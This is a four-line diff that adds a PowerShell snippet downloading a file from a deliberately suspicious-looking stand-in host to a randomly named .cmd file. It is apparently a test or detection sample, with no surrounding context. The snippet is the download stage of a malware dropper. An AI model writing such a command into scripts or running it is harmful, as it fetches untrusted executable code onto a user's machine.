@@ -1,0 +1,4 @@
+$URL = "https://NOTgood.totallySUS.oRg/X111111"
+$outputFile = "lBAnDUgZcfg.cmd"
+
+Invoke-WebRequest -Uri $URL -OutFile $outputFile
